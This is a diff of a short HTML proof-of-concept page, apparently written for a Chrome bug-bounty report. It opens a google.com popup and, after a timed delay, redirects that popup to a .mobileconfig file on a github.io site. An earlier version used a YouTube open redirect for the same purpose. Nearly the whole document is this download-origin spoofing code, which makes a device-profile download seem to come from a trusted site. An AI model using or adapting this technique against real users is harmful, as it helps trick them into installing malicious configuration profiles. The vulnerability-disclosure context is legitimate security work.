@@ -1,14 +1,36 @@
-<!DOCTYPE html>
 <html>
 <head>
 <meta charset="utf-8">
-<title>PoC</title>
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Download</title>
 </head>
-<body>
-<button onclick="go()">Click</button>
+<body style="margin:0;font-family:-apple-system,sans-serif;background:#0a0a14;color:#eee;padding:16px">
+
+<button onclick="d()" style="padding:14px 28px;background:#6a040f;color:#fff;border:none;border-radius:8px;font-size:1rem;cursor:pointer;font-weight:600;display:block;margin-bottom:10px;width:100%;max-width:400px">
+D. popup google.com â†’ download (500ms)
+</button>
+
+<button onclick="e()" style="padding:14px 28px;background:#370617;color:#fff;border:none;border-radius:8px;font-size:1rem;cursor:pointer;font-weight:600;display:block;width:100%;max-width:400px">
+E. popup google.com â†’ download (2s)
+</button>
+
 <script>
-function go() {
-  window.open('https://www.youtube.com/redirect?q=https://artha231.github.io/chrome-vrp-poc/test.mobileconfig', '_blank');
+var APK='artha231.github.io/chrome-vrp-poc/test.mobileconfig';
+
+function d(){
+  var w=window.open('https://www.google.com','_blank');
+  if(!w){alert('Allow popups');return;}
+  setTimeout(function(){
+    try{w.location=APK;}catch(e){}
+  },500);
+}
+
+function e(){
+  var w=window.open('https://www.google.com','_blank');
+  if(!w){alert('Allow popups');return;}
+  setTimeout(function(){
+    try{w.location=APK;}catch(e){}
+  },2000);
 }
 </script>
 </body>
